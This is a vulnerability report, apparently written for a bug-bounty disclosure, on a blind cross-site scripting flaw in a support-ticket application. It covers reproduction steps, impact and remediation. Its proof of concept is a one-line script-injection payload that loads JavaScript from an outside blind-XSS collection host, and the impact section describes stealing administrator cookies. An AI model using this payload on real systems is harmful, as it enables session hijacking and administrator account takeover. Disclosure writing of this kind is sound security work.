@@ -1,0 +1,79 @@
+## Blind XSS Leading to Potential Administrator Account Takeover
+
+**Severity:** Critical  
+**Affected Asset:** `https://contact.pwnedbox.site/`  
+**Affected Functionality:** `view=ticket&id=3`  
+
+## 1. Vulnerability Description
+
+A Blind Cross-Site Scripting (XSS) vulnerability was identified in the application. The application improperly handles user-controlled input, allowing an attacker to submit specially crafted JavaScript payloads that may execute when the submitted content is subsequently accessed by another user.
+
+Unlike Reflected XSS vulnerabilities, the attacker does not necessarily observe JavaScript execution immediately after submitting the payload. Instead, execution may occur later when a support team member, moderator, or administrator accesses the submitted content through the application's internal dashboard.
+
+This creates an opportunity to target privileged users through their normal workflow, resulting in unauthorized actions or administrative account compromise.
+
+## 2. Steps to Reproduce
+
+1. Navigate to the affected application:
+
+```text
+https://contact.pwnedbox.site/index.php?view=ticket&id=3
+```
+
+2. Locate the functionality that accepts user-controlled input.
+3. Submit the following proof-of-concept payload:
+
+```html
+'"><script src=https://xss.report/c/maaya></script>
+```
+
+4. Submit or save the input successfully.
+5. The application accepts the submitted content. JavaScript execution may not be directly observable to the attacker at this stage.
+6. When a support team member, moderator, or administrator subsequently accesses the submitted content through the application's internal dashboard, the application renders the injected content.
+7. Observe that the injected JavaScript executes in the browser of the user viewing the submitted content.
+
+
+## 3. Proof of Concept (PoC) & Evidence
+
+**1. Screenshots:**  
+
+<img width="1497" height="798" alt="Screenshot 2026-11-29 131245" src="https://github.com/user-attachments/assets/c6619064-ebe5-44d0-b134-d459bc1cf3af" />
+<img width="1886" height="670" alt="Screenshot 2026-11-29 131226" src="https://github.com/user-attachments/assets/97965f31-8d07-40ba-aecb-02ce055f769e" />
+
+
+**2. HTML PoC / Video Evidence:**  
+[https://drive.google.com/file/d/1AXCqU-V3GQHkBgNCX7AUyk_E6YNM1FQC/view?usp=sharing]
+
+The attached evidence demonstrates the successful execution of the injected JavaScript payload and the potential security impact of the vulnerability.
+
+## 4. Security Impact
+
+An attacker could exploit this vulnerability to target users who access the submitted content, including support team members and administrators.
+
+Potential security impacts include:
+
+- **Administrator Account Compromise:** When an administrator accesses the affected content, the injected JavaScript executes within their authenticated browser session, allowing an attacker to abuse their privileges, perform unauthorized administrative actions, access sensitive information, collect cookies and gain full control over the administrator's account.
+
+- **Sensitive Information Disclosure:** Information accessible to JavaScript within the application's security context may be exposed.
+- **Potential Mass Account Takeover:** If the compromised administrator has permissions to manage other user accounts, the vulnerability could be leveraged to compromise additional accounts.
+
+Since the payload may execute when privileged personnel access submitted content during their normal workflow, exploitation does not necessarily require the victim to visit an attacker-controlled website or click a specially crafted link.
+
+The overall impact depends on the privileges of the affected user and the application's security controls.
+
+## 5. Remediation
+
+The following security measures are recommended:
+
+1. **HTML Sanitization:** If HTML input is required, use a reputable HTML sanitization library with a strict allowlist.
+2. **Context-Aware Output Encoding:** Properly encode all user-controlled data before rendering it in HTML, JavaScript, attributes, or other output contexts.
+3. **Input Validation:** Validate incoming data against the expected format and permitted characters.
+4. **Content Security Policy (CSP):** Implement a restrictive CSP to reduce the impact of successful XSS exploitation.
+5. **Review Existing Content:** Identify and safely remove or neutralize previously submitted malicious content.
+6. **Secure Administrative Interfaces:** Ensure user-submitted content is safely encoded whenever displayed in internal support, moderation, and administrative dashboards.
+
+## 6. References
+
+- https://owasp.org/www-community/attacks/xss/
+- https://owasp.org/www-project-web-security-testing-guide/
+- https://cwe.mitre.org/data/definitions/79.html
